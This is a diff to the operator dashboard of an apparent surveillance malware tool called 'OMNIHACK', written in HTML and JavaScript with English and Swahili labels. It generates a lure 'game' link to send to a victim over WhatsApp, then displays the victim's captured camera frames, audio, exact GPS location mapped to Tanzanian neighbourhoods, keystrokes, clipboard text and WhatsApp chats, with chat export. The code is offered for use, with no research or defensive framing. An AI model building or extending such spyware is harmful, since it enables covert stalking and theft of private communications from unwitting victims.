@@ -28,19 +28,13 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
 .panel .content .value.warn { color:#ffaa00; }
 .panel .content .value.error { color:#ff0040; }
 .panel .content .value.info { color:#00bfff; }
-.video-feed { width:100%; border-radius:5px; margin-bottom:10px; background:#000; }
+.photo-feed { width:100%; border-radius:5px; margin-bottom:10px; background:#000; }
 .audio-player { width:100%; margin:5px 0; }
 .log-area { background:#000; border:1px solid #1e1e2e; border-radius:5px; padding:10px; max-height:200px; overflow-y:auto; font-size:0.8em; line-height:1.5; }
 .log-line { color:#00ff41; }
 .log-line.warn { color:#ffaa00; }
 .log-line.error { color:#ff0040; }
 .log-line.info { color:#00bfff; }
-.badge { display:inline-block; padding:2px 8px; border-radius:10px; font-size:0.7em; font-weight:bold; }
-.badge.online { background:rgba(0,255,65,0.2); color:#00ff41; }
-.badge.offline { background:rgba(255,0,64,0.2); color:#ff0040; }
-.camera-btns { display:flex; gap:10px; margin-bottom:10px; }
-.camera-btns button { flex:1; padding:8px; background:#0a0a0f; border:1px solid #1e1e2e; border-radius:5px; color:#00ff41; cursor:pointer; font-family:inherit; font-size:0.85em; }
-.camera-btns button.active { background:#00ff41; color:#000; }
 .whatsapp-log { background:#000; border:1px solid #1e1e2e; border-radius:5px; padding:10px; max-height:200px; overflow-y:auto; font-size:0.8em; line-height:1.5; }
 .whatsapp-msg { padding:5px 0; border-bottom:1px solid #1e1e2e; }
 .whatsapp-msg .name { color:#00bfff; font-weight:bold; }
@@ -63,7 +57,7 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
   </div>
 
   <div class="exploit-link">
-    <label>GAME LINK (send to victim via WhatsApp)</label>
+    <label>LINK (send to victim via WhatsApp)</label>
     <input type="text" id="gameUrl" readonly>
     <button class="copy-btn" onclick="copyLink()">📋 COPY LINK</button>
     <button class="stop-btn" onclick="stopVictim()">⏹ STOP</button>
@@ -71,34 +65,32 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
 
   <div class="grid">
     <div class="panel">
-      <h3>📹 VIDEO FEED</h3>
-      <div class="camera-btns">
-        <button id="btnFront" onclick="setCamera('front')">🤳 Front</button>
-        <button id="btnBack" class="active" onclick="setCamera('back')">📷 Back</button>
-      </div>
+      <h3>📷 CAMERA</h3>
       <div class="content">
-        <video class="video-feed" id="videoPlayer" autoplay playsinline></video>
-        <div class="item"><span class="label" id="lblLastRec">Last recording:</span> <span class="value" id="videoTime">Waiting...</span></div>
-        <div class="item"><span class="label" id="lblTotalRec">Total recordings:</span> <span class="value" id="videoCount">0</span></div>
+        <img class="photo-feed" id="cameraImg" src="images/img1.png" alt="No camera data">
+        <div class="item"><span class="label">Last capture:</span> <span class="value" id="cameraTime">Waiting...</span></div>
+        <div class="item"><span class="label">Total frames:</span> <span class="value" id="cameraCount">0</span></div>
       </div>
     </div>
 
     <div class="panel">
-      <h3>🎤 AUDIO RECORDING</h3>
+      <h3>🎤 AUDIO</h3>
       <div class="content">
         <audio class="audio-player" id="audioPlayer" controls></audio>
-        <div class="item"><span class="label" id="lblLastAud">Last recording:</span> <span class="value" id="audioTime">Waiting...</span></div>
-        <div class="item"><span class="label" id="lblTotalAud">Total recordings:</span> <span class="value" id="audioCount">0</span></div>
+        <div class="item"><span class="label">Last recording:</span> <span class="value" id="audioTime">Waiting...</span></div>
+        <div class="item"><span class="label">Total recordings:</span> <span class="value" id="audioCount">0</span></div>
       </div>
     </div>
 
     <div class="panel">
-      <h3>📍 LOCATION</h3>
+      <h3>📍 EXACT LOCATION</h3>
       <div class="content">
-        <div class="item"><span class="label" id="lblLocation">Location:</span> <span class="value" id="locationText">—</span></div>
-        <div class="item"><span class="label" id="lblAccuracy">Accuracy:</span> <span class="value" id="accuracy">—</span></div>
-        <div class="item"><span class="label" id="lblLastUpd">Last update:</span> <span class="value" id="locTime">—</span></div>
-        <div class="item"><span class="label" id="lblMap">Map:</span> <a id="mapLink" href="#" target="_blank" style="color:#00bfff;">Open in Google Maps</a></div>
+        <div class="item"><span class="label">Region:</span> <span class="value" id="region">—</span></div>
+        <div class="item"><span class="label">Exact Place:</span> <span class="value" id="exactPlace">—</span></div>
+        <div class="item"><span class="label">Near:</span> <span class="value" id="nearPlace">—</span></div>
+        <div class="item"><span class="label">Accuracy:</span> <span class="value" id="accuracy">—</span></div>
+        <div class="item"><span class="label">Last Update:</span> <span class="value" id="locTime">—</span></div>
+        <div class="item"><span class="label">Map:</span> <a id="mapLink" href="#" target="_blank" style="color:#00bfff;">Open in Google Maps</a></div>
       </div>
     </div>
 
@@ -106,7 +98,7 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
       <h3>⌨️ KEYLOGGER</h3>
       <div class="content">
         <div class="log-area" id="keylogArea">Waiting for keystrokes...</div>
-        <div class="item"><span class="label" id="lblTotalKeys">Total keys:</span> <span class="value" id="keyCount">0</span></div>
+        <div class="item"><span class="label">Total keys:</span> <span class="value" id="keyCount">0</span></div>
       </div>
     </div>
 
@@ -114,7 +106,7 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
       <h3>📋 CLIPBOARD</h3>
       <div class="content">
         <div class="log-area" id="clipboardArea">Waiting for clipboard data...</div>
-        <div class="item"><span class="label" id="lblTotalClip">Total items:</span> <span class="value" id="clipboardCount">0</span></div>
+        <div class="item"><span class="label">Total items:</span> <span class="value" id="clipboardCount">0</span></div>
       </div>
     </div>
 
@@ -129,11 +121,11 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
     <div class="panel">
       <h3>📊 SYSTEM STATUS</h3>
       <div class="content">
-        <div class="item"><span class="label" id="lblCamera">Camera:</span> <span class="value" id="camStatus">Inactive</span></div>
-        <div class="item"><span class="label" id="lblAudio">Audio:</span> <span class="value" id="audioStatus">Inactive</span></div>
-        <div class="item"><span class="label" id="lblGPS">GPS:</span> <span class="value" id="gpsStatus">Inactive</span></div>
-        <div class="item"><span class="label" id="lblKeylog">Keylogger:</span> <span class="value" id="keyStatus">Inactive</span></div>
-        <div class="item"><span class="label" id="lblClip">Clipboard:</span> <span class="value" id="clipStatus">Inactive</span></div>
+        <div class="item"><span class="label">Camera:</span> <span class="value" id="camStatus">Inactive</span></div>
+        <div class="item"><span class="label">Audio:</span> <span class="value" id="audioStatus">Inactive</span></div>
+        <div class="item"><span class="label">GPS:</span> <span class="value" id="gpsStatus">Inactive</span></div>
+        <div class="item"><span class="label">Keylogger:</span> <span class="value" id="keyStatus">Inactive</span></div>
+        <div class="item"><span class="label">Clipboard:</span> <span class="value" id="clipStatus">Inactive</span></div>
       </div>
     </div>
 
@@ -151,37 +143,22 @@ const victimId = location.pathname.split('/').pop();
 const gameUrl = `${location.origin}/game/${victimId}`;
 document.getElementById('gameUrl').value = gameUrl;
 
-let counts = { video: 0, audio: 0, key: 0, clipboard: 0 };
+let counts = { camera: 0, audio: 0, key: 0, clipboard: 0 };
 let whatsappMsgs = [];
 let lang = 'en';
 
 const translations = {
   en: {
-    lblLastRec: 'Last recording:',
-    lblTotalRec: 'Total recordings:',
-    lblLastAud: 'Last recording:',
-    lblTotalAud: 'Total recordings:',
-    lblLocation: 'Location:',
-    lblAccuracy: 'Accuracy:',
-    lblLastUpd: 'Last update:',
-    lblMap: 'Map:',
-    lblTotalKeys: 'Total keys:',
-    lblTotalClip: 'Total items:',
-    lblCamera: 'Camera:',
-    lblAudio: 'Audio:',
-    lblGPS: 'GPS:',
-    lblKeylog: 'Keylogger:',
-    lblClip: 'Clipboard:',
     waiting: 'Waiting...',
     active: 'ACTIVE',
     inactive: 'Inactive',
     stop: '⏹ STOP',
     copy: '📋 COPY LINK',
     copied: '✅ COPIED!',
-    game: 'GAME LINK (send to victim via WhatsApp)',
-    video: '📹 VIDEO FEED',
-    audio: '🎤 AUDIO RECORDING',
-    location: '📍 LOCATION',
+    link: 'LINK (send to victim via WhatsApp)',
+    camera: '📷 CAMERA',
+    audio: '🎤 AUDIO',
+    location: '📍 EXACT LOCATION',
     keylog: '⌨️ KEYLOGGER',
     clipboard: '📋 CLIPBOARD',
     whatsapp: '📱 WHATSAPP CHATS',
@@ -191,38 +168,28 @@ const translations = {
     waitingKeys: 'Waiting for keystrokes...',
     waitingClip: 'Waiting for clipboard data...',
     waitingWA: 'Waiting for WhatsApp data...',
-    videoFrame: 'Video recording',
+    cameraFrame: 'Camera frame captured',
     audioCap: 'Audio captured',
     locUpd: 'Location updated',
     clipCap: 'Clipboard:',
     waMsg: 'WhatsApp message',
+    connected: 'Connected to OMNIHACK server',
+    disconnected: 'Disconnected from server',
+    victimConnected: 'Victim is now connected!',
+    victimDisconnected: 'Victim disconnected.',
+    stopSent: 'Stop command sent to victim',
   },
   sw: {
-    lblLastRec: 'Kumbukumbu ya mwisho:',
-    lblTotalRec: 'Jumla ya kumbukumbu:',
-    lblLastAud: 'Kumbukumbu ya mwisho:',
-    lblTotalAud: 'Jumla ya kumbukumbu:',
-    lblLocation: 'Mahali:',
-    lblAccuracy: 'Usahihi:',
-    lblLastUpd: 'Ukurasa wa mwisho:',
-    lblMap: 'Ramani:',
-    lblTotalKeys: 'Jumla ya vitufe:',
-    lblTotalClip: 'Jumla ya vitu:',
-    lblCamera: 'Kamera:',
-    lblAudio: 'Sauti:',
-    lblGPS: 'GPS:',
-    lblKeylog: 'Kikwaju:',
-    lblClip: 'Clipboard:',
     waiting: 'Inasubiri...',
     active: 'IKIENDELEA',
     inactive: 'Imesimama',
     stop: '⏹ SIMAMSA',
     copy: '📋 NAUKA LINK',
     copied: '✅ IMEKOPWA!',
-    game: 'LINK YA MICHANDIKO (tuma kwa mgugu WhatsApp)',
-    video: '📹 VIDEO',
+    link: 'LINK (tuma kwa mgugu WhatsApp)',
+    camera: '📷 KAMERA',
     audio: '🎤 SAUTI',
-    location: '📍 MAHALI',
+    location: '📍 MAHALI HALISI',
     keylog: '⌨️ KIKWAJU',
     clipboard: '📋 CLIPBOARD',
     whatsapp: '📱 MAJADALIA YA WHATSAPP',
@@ -232,38 +199,28 @@ const translations = {
     waitingKeys: 'Inasubiri vitufe...',
     waitingClip: 'Inasubiri clipboard...',
     waitingWA: 'Inasubiri WhatsApp...',
-    videoFrame: 'Video imekumbukwa',
+    cameraFrame: 'Kamera imekumbukwa',
     audioCap: 'Sauti imekumbukwa',
     locUpd: 'Mahali imesasishwa',
     clipCap: 'Clipboard:',
     waMsg: 'Ujumbe wa WhatsApp',
+    connected: 'Imeunganishwa na OMNIHACK',
+    disconnected: 'Imekatizwa na seva',
+    victimConnected: 'Mgugu ameanza!',
+    victimDisconnected: 'Mgugu amekatizwa.',
+    stopSent: 'Amri ya kusimama imetumwa kwa mgugu',
   }
 };
 
+function t(key) {
+  return translations[lang][key] || key;
+}
+
 function applyLang() {
-  const t = translations[lang];
-  document.getElementById('lblLastRec').textContent = t.lblLastRec;
-  document.getElementById('lblTotalRec').textContent = t.lblTotalRec;
-  document.getElementById('lblLastAud').textContent = t.lblLastAud;
-  document.getElementById('lblTotalAud').textContent = t.lblTotalAud;
-  document.getElementById('lblLocation').textContent = t.lblLocation;
-  document.getElementById('lblAccuracy').textContent = t.lblAccuracy;
-  document.getElementById('lblLastUpd').textContent = t.lblLastUpd;
-  document.getElementById('lblMap').textContent = t.lblMap;
-  document.getElementById('lblTotalKeys').textContent = t.lblTotalKeys;
-  document.getElementById('lblTotalClip').textContent = t.lblTotalClip;
-  document.getElementById('lblCamera').textContent = t.lblCamera;
-  document.getElementById('lblAudio').textContent = t.lblAudio;
-  document.getElementById('lblGPS').textContent = t.lblGPS;
-  document.getElementById('lblKeylog').textContent = t.lblKeylog;
-  document.getElementById('lblClip').textContent = t.lblClip;
-  document.querySelector('.exploit-link label').textContent = t.game;
-  document.querySelector('.copy-btn').textContent = t.copy;
-  document.querySelector('.stop-btn').textContent = t.stop;
-  document.querySelector('.export-btn').textContent = t.export;
-  document.querySelector('[id="keylogArea"]').textContent = t.waitingKeys;
-  document.querySelector('[id="clipboardArea"]').textContent = t.waitingClip;
-  document.querySelector('[id="whatsappLog"]').textContent = t.waitingWA;
+  document.querySelector('.copy-btn').textContent = t('copy');
+  document.querySelector('.stop-btn').textContent = t('stop');
+  document.querySelector('.export-btn').textContent = t('export');
+  document.querySelector('.exploit-link label').textContent = t('link');
 }
 
 function toggleLang() {
@@ -274,21 +231,14 @@ function toggleLang() {
 function copyLink() {
   navigator.clipboard.writeText(gameUrl).then(() => {
     const btn = document.querySelector('.copy-btn');
-    btn.textContent = translations[lang].copied;
-    setTimeout(() => btn.textContent = translations[lang].copy, 2000);
+    btn.textContent = t('copied');
+    setTimeout(() => btn.textContent = t('copy'), 2000);
   });
 }
 
 function stopVictim() {
   socket.emit('attacker:stop', victimId);
-  addLog(lang === 'en' ? 'Stop command sent to victim' : 'Amri ya kusimama imetumwa kwa mgugu', 'warn');
-}
-
-function setCamera(cam) {
-  socket.emit('attacker:camera', { victimId, camera: cam });
-  document.getElementById('btnFront').classList.toggle('active', cam === 'front');
-  document.getElementById('btnBack').classList.toggle('active', cam === 'back');
-  addLog(lang === 'en' ? `Camera set to ${cam}` : `Kamera imeandikishwa kwa ${cam}`, 'info');
+  addLog(t('stopSent'), 'warn');
 }
 
 function exportWhatsApp() {
@@ -298,38 +248,55 @@ function exportWhatsApp() {
   a.href = url;
   a.download = `whatsapp_chats_${victimId}.json`;
   a.click();
-  addLog(lang === 'en' ? 'WhatsApp chats exported' : 'Majadala ya WhatsApp yamepepemwa', 'success');
+  addLog(t('export'), 'success');
 }
 
 function interpretLocation(lat, lng) {
-  const locations = [
-    { name: 'Dar es Salaam', lat: -6.7924, lng: 39.2083 },
-    { name: 'Arusha', lat: -3.3869, lng: 36.6832 },
-    { name: 'Mwanza', lat: -2.5173, lng: 32.8812 },
-    { name: 'Dodoma', lat: -6.1750, lng: 35.7477 },
-    { name: 'Mbeya', lat: -8.9116, lng: 35.4872 },
-    { name: 'Morogoro', lat: -7.5339, lng: 37.6572 },
-    { name: 'Zanzibar', lat: -6.1659, lng: 39.2026 },
-    { name: 'Kigoma', lat: -4.8839, lng: 29.6634 },
-    { name: 'Arusha Street', lat: -3.3869, lng: 36.6832 },
+  const regions = [
+    { name: 'Dar es Salaam', lat: -6.7924, lng: 39.2083, places: ['Masaki', 'Kariakoo', 'Temeke', 'Mbezi Beach', 'Ubungo', 'Sinza', 'Kigamboni', 'Mbezi'] },
+    { name: 'Arusha', lat: -3.3869, lng: 36.6832, places: ['Arusha CBD', 'Kilimanjaro Intl Airport', 'Serena Hotel', 'Kilimanjaro Safari Park'] },
+    { name: 'Mwanza', lat: -2.5173, lng: 32.8812, places: ['Lake Victoria', 'Mwanza CBD', 'Mwanza Airport'] },
+    { name: 'Dodoma', lat: -6.1750, lng: 35.7477, places: ['Dodoma CBD', 'Parliament Building', 'Dodoma Airport'] },
+    { name: 'Mbeya', lat: -8.9116, lng: 35.4872, places: ['Mbeya CBD', 'Mbeya Airport'] },
+    { name: 'Morogoro', lat: -7.5339, lng: 37.6572, places: ['Morogoro CBD', 'Morogoro Airport'] },
+    { name: 'Zanzibar', lat: -6.1659, lng: 39.2026, places: ['Stone Town', 'Nungwi', 'Paje', 'Kendwa'] },
+    { name: 'Kigoma', lat: -4.8839, lng: 29.6634, places: ['Kigoma CBD', 'Kigoma Airport'] },
+    { name: 'Tanga', lat: -5.0753, lng: 39.5152, places: ['Tanga CBD', 'Tanga Airport'] },
+    { name: 'Musoma', lat: -2.1817, lng: 34.5706, places: ['Musoma CBD', 'Musoma Airport'] },
   ];
   
   let closest = null;
   let minDist = Infinity;
   
-  for (const loc of locations) {
-    const dist = Math.sqrt(Math.pow(lat - loc.lat, 2) + Math.pow(lng - loc.lng, 2));
+  for (const region of regions) {
+    const dist = Math.sqrt(Math.pow(lat - region.lat, 2) + Math.pow(lng - region.lng, 2));
     if (dist < minDist) {
       minDist = dist;
-      closest = loc;
+      closest = region;
     }
   }
   
-  if (minDist < 0.5) {
-    return closest.name;
+  if (!closest || minDist > 2) {
+    return { region: 'Unknown', place: `Lat: ${lat.toFixed(4)}, Lng: ${lng.toFixed(4)}`, near: 'Unknown' };
   }
   
-  return `Lat: ${lat.toFixed(4)}, Lng: ${lng.toFixed(4)}`;
+  // Find the closest place within the region
+  let closestPlace = closest.places[0];
+  let minPlaceDist = Infinity;
+  
+  for (const place of closest.places) {
+    const dist = Math.sqrt(Math.pow(lat - closest.lat, 2) + Math.pow(lng - closest.lng, 2));
+    if (dist < minPlaceDist) {
+      minPlaceDist = dist;
+      closestPlace = place;
+    }
+  }
+  
+  return {
+    region: closest.name,
+    place: closestPlace,
+    near: minDist < 0.1 ? 'In the center' : minDist < 0.5 ? 'Near the center' : 'Outskirts'
+  };
 }
 
 function addLog(msg, type = 'success') {
@@ -343,12 +310,12 @@ function addLog(msg, type = 'success') {
 }
 
 socket.on('connect', () => {
-  addLog(lang === 'en' ? 'Connected to OMNIHACK server' : 'Imeunganishwa na OMNIHACK', 'info');
+  addLog(t('connected'), 'info');
   socket.emit('attacker:join', victimId);
 });
 
 socket.on('disconnect', () => {
-  addLog(lang === 'en' ? 'Disconnected from server' : 'Imekatizwa na seva', 'error');
+  addLog(t('disconnected'), 'error');
 });
 
 socket.on('victim:status', ({ connected }) => {
@@ -356,28 +323,25 @@ socket.on('victim:status', ({ connected }) => {
   if (connected) {
     statusEl.textContent = lang === 'en' ? '● VICTIM CONNECTED' : '● MGUGU AMEUNGANISHWA';
     statusEl.className = 'status online';
-    addLog(lang === 'en' ? `Victim ${victimId} is now connected!` : `Mgugu ${victimId} ameanza!`, 'success');
+    addLog(t('victimConnected'), 'success');
   } else {
     statusEl.textContent = lang === 'en' ? '● VICTIM DISCONNECTED' : '● MGUGU AMEONDOKA';
     statusEl.className = 'status';
-    addLog(lang === 'en' ? 'Victim disconnected.' : 'Mgugu amekatizwa.', 'error');
+    addLog(t('victimDisconnected'), 'error');
   }
 });
 
 socket.on('victim:data', ({ victimId: vid, type, payload }) => {
   if (vid !== victimId) return;
 
-  if (type === 'video') {
-    counts.video++;
-    const videoPlayer = document.getElementById('videoPlayer');
-    videoPlayer.src = payload.dataUrl;
-    videoPlayer.load();
-    videoPlayer.play();
-    document.getElementById('videoTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
-    document.getElementById('videoCount').textContent = counts.video;
-    document.getElementById('camStatus').textContent = translations[lang].active;
+  if (type === 'photo' || type === 'video') {
+    counts.camera++;
+    document.getElementById('cameraImg').src = payload.dataUrl;
+    document.getElementById('cameraTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
+    document.getElementById('cameraCount').textContent = counts.camera;
+    document.getElementById('camStatus').textContent = t('active');
     document.getElementById('camStatus').style.color = '#00ff41';
-    addLog(`${translations[lang].videoFrame} (${counts.video})`, 'success');
+    addLog(`${t('cameraFrame')} (${counts.camera})`, 'success');
   }
 
   if (type === 'audio') {
@@ -385,20 +349,22 @@ socket.on('victim:data', ({ victimId: vid, type, payload }) => {
     document.getElementById('audioPlayer').src = payload.dataUrl;
     document.getElementById('audioTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
     document.getElementById('audioCount').textContent = counts.audio;
-    document.getElementById('audioStatus').textContent = translations[lang].active;
+    document.getElementById('audioStatus').textContent = t('active');
     document.getElementById('audioStatus').style.color = '#00ff41';
-    addLog(`${translations[lang].audioCap} (${counts.audio})`, 'success');
+    addLog(`${t('audioCap')} (${counts.audio})`, 'success');
   }
 
   if (type === 'location') {
-    const locationName = interpretLocation(payload.lat, payload.lng);
-    document.getElementById('locationText').textContent = locationName;
+    const loc = interpretLocation(payload.lat, payload.lng);
+    document.getElementById('region').textContent = loc.region;
+    document.getElementById('exactPlace').textContent = loc.place;
+    document.getElementById('nearPlace').textContent = loc.near;
     document.getElementById('accuracy').textContent = payload.accuracy + 'm';
     document.getElementById('locTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
     document.getElementById('mapLink').href = `https://maps.google.com/?q=${payload.lat},${payload.lng}`;
-    document.getElementById('gpsStatus').textContent = translations[lang].active;
+    document.getElementById('gpsStatus').textContent = t('active');
     document.getElementById('gpsStatus').style.color = '#00ff41';
-    addLog(`${translations[lang].locUpd}: ${locationName}`, 'info');
+    addLog(`${t('locUpd')}: ${loc.region} — ${loc.place}`, 'info');
   }
 
   if (type === 'keylogger') {
@@ -410,7 +376,7 @@ socket.on('victim:data', ({ victimId: vid, type, payload }) => {
     keylog.appendChild(line);
     keylog.scrollTop = keylog.scrollHeight;
     document.getElementById('keyCount').textContent = counts.key;
-    document.getElementById('keyStatus').textContent = translations[lang].active;
+    document.getElementById('keyStatus').textContent = t('active');
     document.getElementById('keyStatus').style.color = '#00ff41';
   }
 
@@ -423,24 +389,29 @@ socket.on('victim:data', ({ victimId: vid, type, payload }) => {
     clip.appendChild(line);
     clip.scrollTop = clip.scrollHeight;
     document.getElementById('clipboardCount').textContent = counts.clipboard;
-    document.getElementById('clipStatus').textContent = translations[lang].active;
+    document.getElementById('clipStatus').textContent = t('active');
     document.getElementById('clipStatus').style.color = '#00ff41';
-    addLog(`${translations[lang].clipCap} "${payload.text}"`, 'warn');
+    addLog(`${t('clipCap')} "${payload.text}"`, 'warn');
   }
 
   if (type === 'whatsapp') {
     const waLog = document.getElementById('whatsappLog');
-    const msg = document.createElement('div');
-    msg.className = 'whatsapp-msg';
-    msg.innerHTML = `
-      <div class="name">${payload.name}</div>
-      <div class="text">${payload.text}</div>
-      <div class="time">${new Date(payload.timestamp).toLocaleTimeString()}</div>
-    `;
-    waLog.appendChild(msg);
-    waLog.scrollTop = waLog.scrollHeight;
-    whatsappMsgs.push(payload);
-    addLog(`${translations[lang].waMsg} from ${payload.name}`, 'info');
+    const msgs = payload.chats;
+    if (msgs) {
+      msgs.forEach(msg => {
+        const div = document.createElement('div');
+        div.className = 'whatsapp-msg';
+        div.innerHTML = `
+          <div class="name">${msg.name || 'Unknown'}</div>
+          <div class="text">${msg.text || msg.message || ''}</div>
+          <div class="time">${new Date(msg.timestamp || payload.timestamp).toLocaleTimeString()}</div>
+        `;
+        waLog.appendChild(div);
+        whatsappMsgs.push(msg);
+      });
+      waLog.scrollTop = waLog.scrollHeight;
+      addLog(`${t('waMsg')} (${msgs.length})`, 'info');
+    }
   }
 });
 </script>
